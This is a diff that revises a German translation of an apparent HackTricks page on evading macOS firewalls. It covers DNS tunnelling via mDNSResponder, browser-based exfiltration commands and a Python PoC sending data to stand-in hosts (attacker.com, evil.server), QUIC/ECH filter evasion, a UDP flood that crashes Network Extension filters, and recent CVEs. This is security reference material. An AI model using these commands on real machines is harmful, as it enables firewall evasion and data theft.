@@ -1,81 +1,93 @@
-# Firewalls unter macOS umgehen
+# <span class="translation-source-anchor" id="macos-bypassing-firewalls"></span>Firewalls unter macOS umgehen
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Gefundene Techniken
+## <span class="translation-source-anchor" id="found-techniques"></span>Gefundene Techniken
 
-Die folgenden Techniken funktionierten nachweislich bei einigen macOS-Firewall-Apps.
+Die folgenden Techniken funktionierten bei einigen Firewall-Apps für macOS.
 
-### Whitelist-Namen missbrauchen
+### <span class="translation-source-anchor" id="abusing-whitelist-names"></span>Whitelist-Namen missbrauchen
 
-- Zum Beispiel die Malware mit Namen bekannter macOS-Prozesse wie **`launchd`** aufrufen
+- Zum Beispiel, indem die Malware nach bekannten macOS-Prozessen wie **`launchd`** benannt wird
 
-### Synthetic Click
+### <span class="translation-source-anchor" id="synthetic-click"></span>Simulierter Klick
 
-- Wenn die Firewall den Benutzer um Erlaubnis bittet, die Malware **auf „Allow“ klicken** lassen
+- Wenn die Firewall den Benutzer um Erlaubnis bittet, die Malware auf **„Erlauben“ klicken** lassen
 
-### **Apple-signierte Binaries verwenden**
+### <span class="translation-source-anchor" id="use-apple-signed-binaries"></span>**Von Apple signierte Binärdateien verwenden**
 
-- Wie **`curl`**, aber auch andere wie **`whois`**
+- Zum Beispiel **`curl`**, aber auch andere wie **`whois`**
 
-### Bekannte Apple-Domains
+### <span class="translation-source-anchor" id="well-known-apple-domains"></span>Bekannte Apple-Domains
 
-Die Firewall könnte Verbindungen zu bekannten Apple-Domains wie **`apple.com`** oder **`icloud.com`** erlauben. iCloud könnte als C2 verwendet werden.
+Die Firewall könnte Verbindungen zu bekannten Apple-Domains wie **`apple.com`** oder **`icloud.com`** zulassen. Und iCloud könnte als C2 verwendet werden.
 
-### Allgemeiner Bypass
+### <span class="translation-source-anchor" id="generic-bypass"></span>Allgemeine Umgehung
 
-Einige Ansätze zum Umgehen von Firewalls
+Einige Ideen, um Firewalls zu umgehen
 
-### Erlaubten Traffic prüfen
+### <span class="translation-source-anchor" id="check-allowed-traffic"></span>Zugelassenen Datenverkehr prüfen
 
-Wenn man den erlaubten Traffic kennt, kann man potenziell in die Whitelist aufgenommene Domains oder Anwendungen identifizieren, die auf diese zugreifen dürfen
+Wenn Sie wissen, welcher Datenverkehr zugelassen ist, können Sie potenziell auf der Whitelist stehende Domains oder Anwendungen identifizieren, die darauf zugreifen dürfen.
+
 ```bash
 lsof -i TCP -sTCP:ESTABLISHED
 ```
-### Missbrauch von DNS
 
-Unter macOS kommuniziert ein Prozess **nicht** selbst mit dem DNS-Server. Die Namensauflösung wird über **XPC** von **`mDNSResponder`** (`/usr/sbin/mDNSResponder`) vermittelt, einem von Apple signierten System-Daemon. Daher verlässt jede Abfrage auf dem Rechner den Host als Traffic **von `mDNSResponder`** und nicht von dem Prozess, der sie angefordert hat. Firewalls vertrauen diesem Daemon daher meist bedingungslos — würde man ihn blockieren, wäre die Namensauflösung für das gesamte System unterbrochen.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="abusing-dns"></span>DNS missbrauchen
+
+Unter macOS kommuniziert ein Prozess **nicht** selbst mit dem DNS-Server. Die Namensauflösung wird über **XPC** von **`mDNSResponder`** (`/usr/sbin/mDNSResponder`), einem von Apple signierten System-Daemon, vermittelt. Daher wird jede Abfrage auf dem Rechner als Datenverkehr **von `mDNSResponder`** aus dem Host gesendet und nicht von dem Prozess, der sie angefordert hat. Firewalls vertrauen diesem Daemon daher meist bedingungslos – würde man ihn blockieren, wäre die Namensauflösung auf dem gesamten System beeinträchtigt.<sup>[[1]](#references)</sup>
 
 Dadurch bleibt DNS ein offener Kanal, selbst wenn die Firewall die eigenen Sockets der Malware blockiert:<sup>[[1]](#references)</sup>
 
 1. Die Malware versucht, eine Verbindung zu `evil.com` herzustellen. Ihre **eigene** ausgehende Verbindung wird von der Firewall geprüft und **blockiert**.
-2. Stattdessen bittet die Malware `mDNSResponder`, `evil.com` über XPC **aufzulösen**.
-3. Die Firewall prüft die daraus resultierende Abfrage, erkennt den vertrauenswürdigen, von Apple signierten Resolver als Ursprung und **erlaubt sie**.
-4. Die Abfrage erreicht den DNS-Server — und wenn der Angreifer den autoritativen Server für `evil.com` betreibt, kontrolliert er beide Seiten des Austauschs.
+2. Stattdessen bittet die Malware `mDNSResponder` über XPC, `evil.com` **aufzulösen** .
+3. Die Firewall prüft die daraus resultierende Abfrage, erkennt den vertrauenswürdigen, von Apple signierten Resolver als Absender und **lässt sie zu**.
+4. Die Abfrage erreicht den DNS-Server – und wenn der Angreifer den autoritativen Server für `evil.com` betreibt, kontrolliert er beide Enden des Austauschs.
 
-Da der Angreifer diese Zone besitzt, ist keine „Verbindung“ erforderlich: Daten werden in den **abgefragten Labels** (z. B. `<encoded-chunk>.evil.com`) herausgeschleust, und Befehle kommen in den **Antwort-Records** (TXT, A, CNAME …) zurück. Dabei handelt es sich um klassisches DNS-Tunnelling über einen vollständig auf der Allowlist stehenden Prozess.
+Da der Angreifer diese Zone kontrolliert, ist niemals eine „Verbindung“ erforderlich: Daten werden in den **abgefragten Labels** herausgeschleust (z. B. `<encoded-chunk>.evil.com`) und Befehle kommen in den **Antwortdatensätzen** zurück (TXT, A, CNAME …) – klassisches DNS-Tunneling über einen vollständig freigegebenen Prozess.
 
-Jeder unprivilegierte Prozess kann den Daemon direkt steuern. Dies ist eine einfache Möglichkeit, zu bestätigen, dass der Pfad offen ist:
+Jeder Prozess ohne besondere Rechte kann den Daemon direkt ansteuern. So lässt sich einfach bestätigen, dass der Zugriff möglich ist:
+
 ```bash
 # resolution is performed by mDNSResponder on the caller's behalf
 dns-sd -G v4v6 evil.com
 ```
-### Über Browser-Apps
+
+### <span class="translation-source-anchor" id="via-browser-apps"></span>Über Browser-Apps
 
 - **oascript**
+
 ```applescript
 tell application "Safari"
-run
-tell application "Finder" to set visible of process "Safari" to false
-make new document
-set the URL of document 1 to "https://attacker.com?data=data%20to%20exfil
+    run
+    tell application "Finder" to set visible of process "Safari" to false
+    make new document
+    set the URL of document 1 to "https://attacker.com?data=data%20to%20exfil
 end tell
 ```
+
 - Google Chrome
+
 ```bash
 "Google Chrome" --crash-dumps-dir=/tmp --headless "https://attacker.com?data=data%20to%20exfil"
 ```
+
 - Firefox
+
 ```bash
 firefox-bin --headless "https://attacker.com?data=data%20to%20exfil"
 ```
+
 - Safari
+
 ```bash
 open -j -a Safari "https://attacker.com?data=data%20to%20exfil"
 ```
-### Über Process Injections
 
-Wenn du **Code in einen Process injizieren** kannst, der Verbindungen zu jedem Server herstellen darf, könntest du den Firewall-Schutz umgehen:
+### <span class="translation-source-anchor" id="via-processes-injections"></span>Über Prozessinjektionen
+
+Wenn du **Code in einen Prozess einschleusen** kannst, der eine Verbindung zu einem beliebigen Server herstellen darf, kannst du die Firewall-Schutzmaßnahmen umgehen:
 
 
 {{#ref}}
@@ -84,31 +96,36 @@ macos-proces-abuse/
 
 ---
 
-## Aktuelle macOS-Firewall-Bypass-Schwachstellen (2023-2025)
+## <span class="translation-source-anchor" id="recent-macos-firewall-bypass-vulnerabilities-2023-2025"></span>Aktuelle Schwachstellen zur Umgehung der macOS-Firewall (2023–2025)
 
-### Bypass des Web content filter (Screen Time) – **CVE-2024-44206**
-Im Juli 2024 hat Apple einen kritischen Bug in Safari/WebKit gepatcht, der den systemweiten „Web content filter“ beschädigte, der von der elterlichen Kontrolle durch Screen Time verwendet wird.
-Eine speziell erstellte URI (zum Beispiel mit doppelt URL-encodiertem „://“) wird von der Screen-Time-ACL nicht erkannt, aber von WebKit akzeptiert, sodass die Anfrage ungefiltert gesendet wird. Jeder Process, der eine URL öffnen kann (einschließlich sandboxed oder unsigned Code), kann dadurch Domains erreichen, die vom Benutzer oder einem MDM-Profil ausdrücklich blockiert wurden.<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="web-content-filter-screen-time-bypass--cve-2024-44206"></span>Umgehung des Webinhaltsfilters (Bildschirmzeit) – **CVE-2024-44206**
+Im Juli 2024 behob Apple einen kritischen Fehler in Safari/WebKit, der den systemweiten „Webinhaltsfilter“ für die Kindersicherung von Bildschirmzeit beeinträchtigte.
+Ein speziell präparierter URI (zum Beispiel mit doppelt URL-kodiertem „://“) wird von der ACL für Bildschirmzeit nicht erkannt, aber von WebKit akzeptiert, sodass die Anfrage ungefiltert nach außen gesendet wird. Jeder Prozess, der eine URL öffnen kann (einschließlich Sandbox- oder nicht signiertem Code), kann daher Domains erreichen, die vom Benutzer oder einem MDM-Profil ausdrücklich blockiert wurden.<sup>[[2]](#references)</sup>
 
 Praktischer Test (ungepatchtes System):
+
 ```bash
 open "http://attacker%2Ecom%2F./"   # should be blocked by Screen Time
 # if the patch is missing Safari will happily load the page
 ```
-### Fehler bei der Reihenfolge von Packet-Filter-(PF-)Regeln in frühen macOS-14-„Sonoma“-Versionen
-Während des macOS-14-Betazyklus führte Apple eine Regression im userspace wrapper um **`pfctl`** ein.
-Regeln, die mit dem Schlüsselwort `quick` hinzugefügt wurden (von vielen VPN kill-switches verwendet), wurden stillschweigend ignoriert. Dadurch kam es zu traffic leaks, selbst wenn eine VPN-/Firewall-GUI *blocked* meldete. Der Fehler wurde von mehreren VPN-Anbietern bestätigt und in RC 2 (Build 23A344) behoben.<sup>[[6]](#references)</sup>
 
-Schneller leak-check:
+### <span class="translation-source-anchor" id="packet-filter-pf-rule-ordering-bug-in-early-macos-14-sonoma"></span>Fehler bei der Regelreihenfolge des Packet Filters (PF) in frühen Versionen von macOS 14 „Sonoma“
+Während des Beta-Zyklus von macOS 14 führte Apple eine Regression in der Userspace-Wrapper-Software für **`pfctl`** ein.
+Regeln, die mit dem Schlüsselwort `quick` hinzugefügt wurden (wie sie viele VPN-Killswitches verwenden), wurden stillschweigend ignoriert. Dadurch kam es zu Datenlecks, obwohl die VPN-/Firewall-Oberfläche *blockiert* meldete. Der Fehler wurde von mehreren VPN-Anbietern bestätigt und in RC 2 (Build 23A344) behoben.<sup>[[6]](#references)</sup>
+
+Schnelltest auf Datenlecks:
+
 ```bash
 pfctl -sr | grep quick       # rules are present…
 sudo tcpdump -n -i en0 not port 53   # …but packets still leave the interface
 ```
-### Missbrauch von Apple-signierten helper services (legacy – vor macOS 11.2)
-Vor macOS 11.2 erlaubte die **`ContentFilterExclusionList`** etwa 50 Apple-Binaries wie **`nsurlsessiond`** und den App Store, sämtliche mit dem Network Extension framework implementierten Socket-Filter-Firewalls (LuLu, Little Snitch usw.) zu umgehen.
-Malware konnte einfach einen ausgeschlossenen Prozess spawn oder Code in diesen injecten und den eigenen Traffic über den bereits erlaubten Socket tunneln. Apple entfernte die Exclusion List in macOS 11.2 vollständig, aber die Technik ist weiterhin auf Systemen relevant, die nicht aktualisiert werden können.<sup>[[3]](#references)</sup>
 
-Beispiel für einen Proof-of-Concept (vor 11.2):
+### <span class="translation-source-anchor" id="abusing-apple-signed-helper-services-legacy--pre-macos-112"></span>Missbrauch von Apple-signierten Hilfsdiensten (veraltet – vor macOS 11.2)
+Vor macOS 11.2 ermöglichte die **`ContentFilterExclusionList`** etwa 50 Apple-Binärdateien, etwa **`nsurlsessiond`** und dem App Store, alle Socket-Filter-Firewalls zu umgehen, die mit dem Network-Extension-Framework implementiert wurden (LuLu, Little Snitch usw.).
+Malware konnte einfach einen ausgenommenen Prozess starten – oder Code in ihn einschleusen – und ihren eigenen Datenverkehr über den bereits zugelassenen Socket tunneln. Apple entfernte die Ausnahmeliste in macOS 11.2 vollständig. Die Methode ist jedoch weiterhin für Systeme relevant, die nicht aktualisiert werden können.<sup>[[3]](#references)</sup>
+
+Beispiel für einen Proof of Concept (vor 11.2):
+
 ```python
 import subprocess, socket
 # Launch excluded App Store helper (path collapsed for clarity)
@@ -117,60 +134,65 @@ subprocess.Popen(['/System/Applications/App\\ Store.app/Contents/MacOS/App Store
 s = socket.create_connection(("evil.server", 443))
 s.send(b"exfil...")
 ```
-### QUIC/ECH zum Umgehen von Network Extension-Domainfiltern (macOS 12+)
-NEFilter Packet/Data Providers stützen sich auf SNI/ALPN im TLS ClientHello. Mit **HTTP/3 über QUIC (UDP/443)** und **Encrypted Client Hello (ECH)** bleibt der SNI verschlüsselt, NetExt kann den Datenstrom nicht analysieren, und Hostname-Regeln schlagen häufig als **fail-open** fehl, sodass Malware blockierte Domains erreichen kann, ohne DNS zu verwenden.<sup>[[5]](#references)</sup>
 
-Minimaler PoC:
+### <span class="translation-source-anchor" id="quicech-to-evade-network-extension-domain-filters-macos-12"></span>QUIC/ECH zur Umgehung von Network-Extension-Domainfiltern (macOS 12+)
+NEFilter-Paket-/Datenanbieter orientieren sich an SNI/ALPN des TLS-ClientHello. Bei **HTTP/3 über QUIC (UDP/443)** und **Encrypted Client Hello (ECH)** bleibt das SNI verschlüsselt, NetExt kann den Datenverkehr nicht analysieren und Hostnamenregeln versagen oft im Fail-open-Modus. So kann Malware gesperrte Domains erreichen, ohne DNS zu verwenden.<sup>[[5]](#references)</sup>
+
+Minimales PoC:
+
 ```bash
 # Chrome/Edge – force HTTP/3 and ECH
 /Applications/Google\ Chrome.app/Contents/MacOS/Google\ Chrome \
---enable-quic --origin-to-force-quic-on=attacker.com:443 \
---enable-features=EncryptedClientHello --user-data-dir=/tmp/h3test \
-https://attacker.com/payload
+  --enable-quic --origin-to-force-quic-on=attacker.com:443 \
+  --enable-features=EncryptedClientHello --user-data-dir=/tmp/h3test \
+  https://attacker.com/payload
 
 # cURL 8.10+ built with quiche
 curl --http3-only https://attacker.com/payload
 ```
-Wenn QUIC/ECH weiterhin aktiviert ist, stellt dies einen einfachen Weg dar, die Hostname-Filterung zu umgehen.
 
-### Instabilität der macOS-15-„Sequoia“-Network-Extension (2024–2025)
-Frühe Builds von 15.0/15.1 bringen Filter von Drittanbietern für die **Network Extension** (LuLu, Little Snitch, Defender, SentinelOne usw.) zum Absturz. Wenn der Filter neu gestartet wird, verwirft macOS seine Flow-Regeln, und viele Produkte arbeiten bei einem Ausfall standardmäßig offen („fail-open“). Das Überfluten des Filters mit Tausenden kurzen UDP-Flows (oder das Erzwingen von QUIC/ECH) kann den Absturz wiederholt auslösen und ein Zeitfenster für C2/Exfiltration schaffen, während die GUI weiterhin behauptet, dass die Firewall ausgeführt wird.<sup>[[4]](#references)</sup>
+Wenn QUIC/ECH weiterhin aktiviert ist, ist dies ein einfacher Weg, Hostnamenfilter zu umgehen.
 
-Schnelle Reproduktion (sichere Labor-Maschine):
+### <span class="translation-source-anchor" id="macos-15-sequoia-network-extension-instability-20242025"></span>Instabilität der Network Extension in macOS 15 „Sequoia“ (2024–2025)
+Frühe Versionen von 15.0/15.1 bringen Filter von Drittanbietern für **Network Extension** (LuLu, Little Snitch, Defender, SentinelOne usw.) zum Absturz. Beim Neustart des Filters verwirft macOS dessen Datenflussregeln, und viele Produkte versagen im Fail-open-Modus. Tausende kurze UDP-Datenflüsse zu erzeugen (oder QUIC/ECH zu erzwingen) kann den Absturz wiederholt auslösen und ein Zeitfenster für C2/Exfiltration öffnen, während die grafische Oberfläche weiterhin anzeigt, dass die Firewall läuft.<sup>[[4]](#references)</sup>
+
+Schnelle Reproduktion (sichere Testumgebung):
+
 ```bash
 # create many short UDP flows to exhaust NE filter queues
 python3 - <<'PY'
 import socket, os
 for i in range(5000):
-s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-s.sendto(b'X'*32, ('1.1.1.1', 53))
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    s.sendto(b'X'*32, ('1.1.1.1', 53))
 PY
 # watch for NetExt crash / reconnect loop
 log stream --predicate 'subsystem == "com.apple.networkextension"' --style syslog
 ```
+
 ---
 
-## Tipps für moderne macOS-Systeme
+## <span class="translation-source-anchor" id="tooling-tips-for-modern-macos"></span>Tipps zu Tools für moderne macOS-Versionen
 
-1. Untersuche die aktuellen PF-Regeln, die GUI-Firewalls generieren:
-```bash
-sudo pfctl -a com.apple/250.ApplicationFirewall -sr
-```
-2. Ermittle Binaries, die bereits das *outgoing-network*-Entitlement besitzen (nützlich für piggy-backing):
-```bash
-codesign -d --entitlements :- /path/to/bin 2>/dev/null \
-| plutil -extract com.apple.security.network.client xml1 -o - -
-```
-3. Registriere programmgesteuert deinen eigenen Network Extension Content Filter in Objective-C/Swift.
-Ein minimales rootless PoC, das Pakete an einen lokalen Socket weiterleitet, ist im Quellcode von Patrick Wardles **LuLu** verfügbar.
+1. Aktuelle PF-Regeln untersuchen, die von GUI-Firewalls erstellt werden:
+   ```bash
+   sudo pfctl -a com.apple/250.ApplicationFirewall -sr
+   ```
+2. Binärdateien auflisten, die bereits die Berechtigung *outgoing-network* besitzen (nützlich, um sich an sie anzuhängen):
+   ```bash
+   codesign -d --entitlements :- /path/to/bin 2>/dev/null \
+       | plutil -extract com.apple.security.network.client xml1 -o - -
+   ```
+3. Programmgesteuert einen eigenen Network-Extension-Content-Filter in Objective-C/Swift registrieren.  
+   Ein minimales Rootless-PoC, das Pakete an einen lokalen Socket weiterleitet, ist im **LuLu** -Quellcode von Patrick Wardle verfügbar.
 
-## Referenzen
+## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [DEF CON 26 - Patrick Wardle - Fire & Ice: Making and Breaking macOS Firewalls](https://www.youtube.com/watch?v=UlT5KFTMn2k)
-- [2] [Apple-Web-Content-Filter-Bypass ermöglicht uneingeschränkten Zugriff auf blockierte Inhalte (CVE-2024-44206) - Nosebeard Labs](https://nosebeard.co/advisories/nbl-001.html)
-- [3] [Apple entfernt macOS-Funktion, die Apps das Umgehen der Firewall-Sicherheit ermöglichte - The Hacker News](https://thehackernews.com/2021/01/apple-removes-macos-feature-that.html)
-- [4] [Cybersecurity-Produkte fallen nach dem macOS-Sequoia-Update aus - SecurityWeek](https://www.securityweek.com/cybersecurity-products-conking-out-after-macos-sequoia-update/)
-- [5] [Verwende den Netzwerkschutz, um macOS-Verbindungen zu schädlichen Websites zu verhindern - Microsoft Defender for Endpoint | Microsoft Learn](https://learn.microsoft.com/en-us/defender-endpoint/network-protection-macos)
-- [6] [macOS-14-Sonoma-Firewall-Bug behoben! - Mullvad VPN Blog](https://mullvad.net/en/blog/2023/9/22/macos-14-sonoma-firewall-bug-fixed)
+- [1] [DEF CON 26 - Patrick Wardle - Fire & Ice: macOS-Firewalls erstellen und durchbrechen](https://www.youtube.com/watch?v=UlT5KFTMn2k)
+- [2] [Umgehung des Apple-Webinhaltsfilters ermöglicht uneingeschränkten Zugriff auf gesperrte Inhalte (CVE-2024-44206) - Nosebeard Labs](https://nosebeard.co/advisories/nbl-001.html)
+- [3] [Apple entfernt macOS-Funktion, mit der Apps die Firewall-Sicherheit umgehen konnten - The Hacker News](https://thehackernews.com/2021/01/apple-removes-macos-feature-that.html)
+- [4] [Cybersicherheitsprodukte fallen nach macOS-Sequoia-Update aus - SecurityWeek](https://www.securityweek.com/cybersecurity-products-conking-out-after-macos-sequoia-update/)
+- [5] [Netzwerkschutz verwenden, um Verbindungen von macOS zu schädlichen Websites zu verhindern - Microsoft Defender for Endpoint | Microsoft Learn](https://learn.microsoft.com/en-us/defender-endpoint/network-protection-macos)
+- [6] [Firewall-Fehler in macOS 14 Sonoma behoben! - Mullvad-VPN-Blog](https://mullvad.net/en/blog/2023/9/22/macos-14-sonoma-firewall-bug-fixed)
 
 {{#include ../../banners/hacktricks-training.md}}
